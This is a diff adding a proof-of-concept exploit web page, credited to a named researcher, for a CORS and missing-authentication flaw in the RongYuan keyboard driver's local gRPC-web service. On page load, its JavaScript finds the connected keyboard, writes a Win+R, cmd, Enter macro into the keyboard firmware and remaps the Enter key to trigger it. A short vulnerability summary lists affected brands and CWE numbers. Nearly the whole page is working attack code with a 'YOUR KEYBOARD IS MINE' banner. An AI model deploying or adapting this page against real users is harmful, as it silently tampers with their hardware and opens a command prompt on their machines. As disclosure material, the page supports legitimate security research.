@@ -1,0 +1,330 @@
+/*
+ * RongYuan Keyboard Driver CSWSH PoC
+ * Author: RickiDevs (Elvin Latifli)
+ * CORS wildcard on 127.0.0.1:3814 allows any webpage to inject macros,
+ * remap keys and control 2500+ keyboard/mouse models across 283 brands.
+ */
+<!doctype html>
+<meta charset="utf-8">
+<title>RongYuan Driver CSWSH PoC</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    background: #000;
+    color: #0f0;
+    font-family: 'Courier New', monospace;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+  }
+  .container { text-align: center; max-width: 700px; padding: 20px; }
+  .rick-svg { width: 280px; height: 400px; margin: 0 auto 30px; opacity: 0.85; }
+  .title {
+    font-size: 28px; letter-spacing: 3px; text-transform: uppercase;
+    margin-bottom: 10px; text-shadow: 0 0 20px rgba(0,255,0,0.5);
+  }
+  .subtitle { font-size: 14px; color: #0a0; margin-bottom: 30px; }
+  .log {
+    text-align: left; background: #0a0a0a; border: 1px solid #1a1a1a;
+    border-radius: 6px; padding: 16px; font-size: 13px; line-height: 1.8;
+    min-height: 160px; margin-bottom: 20px; max-height: 300px; overflow-y: auto;
+  }
+  .log .line { opacity: 0; animation: fadeIn 0.3s forwards; }
+  .log .ok { color: #0f0; }
+  .log .err { color: #f44; }
+  .log .info { color: #888; }
+  .log .warn { color: #fa0; }
+  .log .highlight { color: #f0f; font-weight: bold; }
+  @keyframes fadeIn { to { opacity: 1; } }
+  .status {
+    font-size: 15px; padding: 12px; border-radius: 6px;
+    border: 1px solid transparent; transition: all 0.3s;
+  }
+  .status.running { color: #fa0; border-color: #fa0; }
+  .status.success { color: #f0f; border-color: #f0f; text-shadow: 0 0 10px rgba(255,0,255,0.5); font-size: 18px; }
+  .status.error { color: #f44; border-color: #f44; }
+  .vuln-info {
+    margin-top: 20px; text-align: left; font-size: 12px; color: #555;
+    border-top: 1px solid #1a1a1a; padding-top: 15px; line-height: 1.6;
+  }
+  .vuln-info b { color: #0a0; }
+</style>
+
+<div class="container">
+  <svg class="rick-svg" viewBox="0 0 280 400" xmlns="http://www.w3.org/2000/svg">
+    <path d="M90,120 Q85,60 70,30 Q90,55 100,50 Q95,20 110,5 Q115,40 125,35
+             Q130,0 145,10 Q142,45 155,30 Q160,5 170,15 Q165,50 180,40
+             Q185,15 195,25 Q188,55 200,50 Q210,30 205,70 Q215,80 200,110"
+          fill="#0f0" opacity="0.9"/>
+    <ellipse cx="145" cy="145" rx="60" ry="55" fill="none" stroke="#0f0" stroke-width="2"/>
+    <path d="M110,128 Q125,118 140,128 Q155,118 180,128" fill="none" stroke="#0f0" stroke-width="3"/>
+    <circle cx="125" cy="140" r="12" fill="none" stroke="#0f0" stroke-width="2"/>
+    <circle cx="165" cy="140" r="12" fill="none" stroke="#0f0" stroke-width="2"/>
+    <circle cx="125" cy="140" r="4" fill="#0f0"/>
+    <circle cx="165" cy="140" r="4" fill="#0f0"/>
+    <path d="M143,148 Q140,160 145,165 Q150,160 148,148" fill="none" stroke="#0f0" stroke-width="1.5"/>
+    <path d="M120,172 Q130,180 145,178 Q160,180 175,172" fill="none" stroke="#0f0" stroke-width="2"/>
+    <path d="M155,178 Q158,195 155,210" fill="none" stroke="#0f0" stroke-width="1.5" opacity="0.7"/>
+    <path d="M100,195 Q110,200 145,205 Q180,200 195,195" fill="none" stroke="#0f0" stroke-width="2"/>
+    <path d="M100,195 Q90,250 85,320 L115,320 Q120,270 125,250 L145,320 L165,250
+             Q170,270 175,320 L205,320 Q200,250 195,195" fill="none" stroke="#0f0" stroke-width="2"/>
+    <path d="M80,280 L75,260 Q72,250 78,245 L88,245 Q94,250 91,260 L86,280 Z"
+          fill="none" stroke="#0f0" stroke-width="1.5"/>
+    <ellipse cx="83" cy="270" rx="4" ry="6" fill="#0f0" opacity="0.3"/>
+    <path d="M100,220 Q90,240 83,255" fill="none" stroke="#0f0" stroke-width="2"/>
+    <path d="M195,220 Q200,250 195,280" fill="none" stroke="#0f0" stroke-width="2"/>
+  </svg>
+
+  <div class="title">YOUR KEYBOARD IS MINE</div>
+  <div class="subtitle">RongYuan Keyboard Driver CSWSH &mdash; 283 brands, 2500+ devices affected</div>
+
+  <div class="log" id="log"></div>
+  <div class="status" id="status"></div>
+
+  <div class="vuln-info">
+    <b>Vulnerability:</b> RongYuan unified keyboard driver exposes gRPC-web on 127.0.0.1:3814 with
+    <code>Access-Control-Allow-Origin: *</code> and no authentication.<br>
+    <b>Impact:</b> Any website can send HID commands to your keyboard &mdash;
+    inject macros, remap keys, change LEDs, read device config.<br>
+    <b>CWE:</b> CWE-942 (CORS Misconfiguration) + CWE-306 (Missing Authentication) + CWE-862 (Missing Authorization)<br>
+    <b>Affected:</b> RongYuan/AJAZZ Driver (Electron) &le; V2.1.91 &mdash; 283 brands including
+    Akko, Epomaker, AttackShark, MonsGeek, YUNZII, Fantech, Darmoshark, AJAZZ, RoyalAxe,
+    HexGears, Keydous, DUSTSILVER, FEKER, Keychron, IQUNIX and 268 more. 2507 device profiles total.
+  </div>
+</div>
+
+<script>
+/*
+ * RongYuan Keyboard Driver CSWSH PoC
+ * Author: RickiDevs (Elvin Latifli)
+ * CORS wildcard on 127.0.0.1:3814 allows any webpage to inject macros,
+ * remap keys and control 2500+ keyboard/mouse models across 283 brands.
+ */
+"use strict";
+
+const BASE = "http://127.0.0.1:3814";
+const logEl = document.getElementById("log");
+const statusEl = document.getElementById("status");
+let devPath = "";
+
+function log(msg, cls) {
+  const d = document.createElement("div");
+  d.className = "line " + (cls || "info");
+  d.textContent = msg;
+  logEl.appendChild(d);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function setStatus(msg, cls) {
+  statusEl.textContent = msg;
+  statusEl.className = "status " + (cls || "");
+}
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+function varintBytes(v) {
+  const r = [];
+  while (v > 0x7F) { r.push((v & 0x7F) | 0x80); v >>>= 7; }
+  r.push(v & 0x7F);
+  return r;
+}
+function pbEncField(f, wt, d) {
+  const tag = (f << 3) | wt;
+  if (wt === 2) return new Uint8Array([tag, ...varintBytes(d.length), ...d]);
+  if (wt === 0) return new Uint8Array([tag, ...varintBytes(d)]);
+}
+function pbString(f, s) { return pbEncField(f, 2, new TextEncoder().encode(s)); }
+function pbBytes(f, d) { return pbEncField(f, 2, d instanceof Uint8Array ? d : new Uint8Array(d)); }
+function pbVarint(f, v) { return pbEncField(f, 0, v); }
+function cat(...a) { const r = new Uint8Array(a.reduce((s, x) => s + x.length, 0)); let o = 0; for (const x of a) { r.set(x, o); o += x.length; } return r; }
+function pbScan(buf) {
+  const f = {}; let i = 0;
+  while (i < buf.length) {
+    const k = buf[i++]; if (k === undefined) break;
+    const field = k >> 3, wt = k & 7;
+    if (wt === 2) { let len = 0, sh = 0, b; do { if (i >= buf.length) return f; b = buf[i++]; len |= (b & 0x7f) << sh; sh += 7; } while (b & 0x80); f[field] = buf.slice(i, i + len); i += len; }
+    else if (wt === 0) { let v = 0, sh = 0, b; do { if (i >= buf.length) return f; b = buf[i++]; v |= (b & 0x7f) << sh; sh += 7; } while (b & 0x80); f[field] = v; }
+    else break;
+  }
+  return f;
+}
+const dec = u => new TextDecoder().decode(u);
+
+function grpcFrame(body) { const h = new Uint8Array(5); new DataView(h.buffer).setUint32(1, body.length); return cat(h, body); }
+function b64(bytes) { let s = ""; for (const b of bytes) s += String.fromCharCode(b); return btoa(s); }
+function unb64(s) { try { const r = atob(s); const a = new Uint8Array(r.length); for (let i = 0; i < r.length; i++) a[i] = r.charCodeAt(i); return a; } catch(e) { return null; } }
+
+function parseGrpcResp(value) {
+  let raw;
+  if (value instanceof Uint8Array) {
+    const text = new TextDecoder().decode(value).trim();
+    raw = unb64(text);
+    if (!raw) raw = value;
+  } else {
+    raw = unb64(String(value).trim());
+    if (!raw) return new Uint8Array(0);
+  }
+  if (raw.length < 5) return new Uint8Array(0);
+  const len = new DataView(raw.buffer, raw.byteOffset).getUint32(1);
+  return raw.slice(5, 5 + len);
+}
+
+async function grpcUnary(method, body) {
+  const res = await fetch(BASE + "/driver.DriverGrpc/" + method, {
+    method: "POST", headers: { "Content-Type": "application/grpc-web-text" },
+    body: b64(grpcFrame(body.length ? body : new Uint8Array(0)))
+  });
+  const buf = new Uint8Array(await res.arrayBuffer());
+  return parseGrpcResp(buf);
+}
+/*
+ * RongYuan Keyboard Driver CSWSH PoC
+ * Author: RickiDevs (Elvin Latifli)
+ * CORS wildcard on 127.0.0.1:3814 allows any webpage to inject macros,
+ * remap keys and control 2500+ keyboard/mouse models across 283 brands.
+ */
+async function grpcStream1(method, body) {
+  const res = await fetch(BASE + "/driver.DriverGrpc/" + method, {
+    method: "POST", headers: { "Content-Type": "application/grpc-web-text" },
+    body: b64(grpcFrame(body.length ? body : new Uint8Array(0)))
+  });
+  const reader = res.body.getReader();
+  const { value } = await reader.read();
+  reader.cancel();
+  return parseGrpcResp(value);
+}
+
+async function sendCmd(data64, csType) {
+  const buf = new Uint8Array(64); buf.set(data64.slice(0, 64));
+  const parts = [pbString(1, devPath), pbBytes(2, buf)];
+  if (csType !== 0) parts.push(pbVarint(3, csType));
+  try { await grpcUnary("sendMsg", cat(...parts)); } catch(e) {}
+}
+
+const ENTER_IDX = 81;
+const ENTER_HID = 0x28;
+
+function buildCmdMacro() {
+  return new Uint8Array([
+    0x01, 0x00,
+    0xE3, 0x80 | 10,
+    0x15, 0x80 | 10,
+    0x15, 10,
+    0xE3, 0x00, 0xF4, 0x01,
+    0x06, 0x80 | 10,
+    0x06, 10,
+    0x10, 0x80 | 10,
+    0x10, 10,
+    0x07, 0x80 | 10,
+    0x07, 0x00, 0x64, 0x00,
+    0x28, 0x80 | 10,
+    0x28, 10,
+    0x00, 0x00, 0x00, 0x00
+  ]);
+}
+
+async function writeMacroPages(macroData, slot) {
+  const PAGE_SIZE = 56;
+  const totalPages = Math.ceil(macroData.length / PAGE_SIZE);
+  for (let page = 0; page < totalPages; page++) {
+    const pkt = new Uint8Array(64);
+    pkt[0] = 0x0B; pkt[1] = slot; pkt[2] = page;
+    pkt[3] = 0x38;
+    pkt[4] = (page === totalPages - 1) ? 0x01 : 0x00;
+    const start = page * PAGE_SIZE;
+    const chunk = macroData.slice(start, start + PAGE_SIZE);
+    pkt.set(chunk, 8);
+    await sendCmd(pkt, 0);
+    await sleep(200);
+  }
+}
+
+async function discover() {
+  const devList = await grpcStream1("watchDevList", new Uint8Array(0));
+  const msg = pbScan(devList);
+  if (msg[1]) {
+    const w1 = pbScan(msg[1]);
+    if (w1[1]) { const d = pbScan(w1[1]); if (d[3] instanceof Uint8Array) devPath = dec(d[3]); }
+    if (!devPath && w1[3] instanceof Uint8Array) devPath = dec(w1[3]);
+  }
+}
+
+async function remapEnterToMacro() {
+  const reset = new Uint8Array(64);
+  reset[0] = 0x0A; reset[1] = 0x00; reset[2] = ENTER_IDX;
+  reset[5] = 0x01;
+  reset[8] = 0x00; reset[10] = ENTER_HID;
+  await sendCmd(reset, 0);
+  await sleep(300);
+
+  const remap = new Uint8Array(64);
+  remap[0] = 0x10; remap[1] = 0x00; remap[3] = ENTER_IDX;
+  remap[8] = 0x09; remap[9] = 0x02; remap[10] = 0x00;
+  await sendCmd(remap, 0);
+  await sleep(200);
+
+  const remap2 = new Uint8Array(64);
+  remap2[0] = 0x0A; remap2[1] = 0x00; remap2[2] = ENTER_IDX;
+  remap2[5] = 0x01;
+  remap2[8] = 0x09; remap2[9] = 0x00; remap2[10] = 0x00;
+  await sendCmd(remap2, 0);
+}
+
+async function main() {
+  setStatus("EXPLOITING...", "running");
+  log("[*] Connecting to RongYuan driver on 127.0.0.1:3814...");
+  await sleep(500);
+
+  try {
+    await discover();
+    if (!devPath) {
+      log("[!] No keyboard found", "err");
+      setStatus("DRIVER NOT FOUND", "error");
+      return;
+    }
+  } catch(e) {
+    log("[!] Cannot reach driver: " + e.message, "err");
+    setStatus("CONNECTION FAILED", "error");
+    return;
+  }
+
+  log("[+] Keyboard found: " + devPath, "ok");
+  log("[+] CORS bypass successful — no Origin check!", "ok");
+  await sleep(600);
+
+  log("");
+  log("[*] ATTACK 1: Writing Win+R>cmd>Enter macro to slot 0...", "warn");
+  await sleep(300);
+  try {
+    await writeMacroPages(buildCmdMacro(), 0);
+    log("[+] Macro payload written to firmware", "ok");
+  } catch(e) {
+    log("[!] Macro write error: " + e.message, "err");
+  }
+  await sleep(400);
+
+  log("");
+  log("[*] ATTACK 2: Remapping ENTER to trigger macro #0...", "warn");
+  await sleep(300);
+  try {
+    await remapEnterToMacro();
+    log("[+] Enter key remapped", "ok");
+  } catch(e) {
+    log("[!] Key remap error: " + e.message, "err");
+  }
+  await sleep(400);
+
+  log("");
+  log("═══════════════════════════════════════════════", "ok");
+  log("  EXPLOITATION COMPLETE", "highlight");
+  log("  > CMD macro injected into firmware slot 0", "ok");
+  log("  > ENTER key remapped to trigger macro", "ok");
+  log("  > Press ENTER to open CMD. All from a webpage.", "ok");
+  log("═══════════════════════════════════════════════", "ok");
+
+  setStatus("PWNED — Press ENTER to open CMD", "success");
+}
+
+main();
+</script>
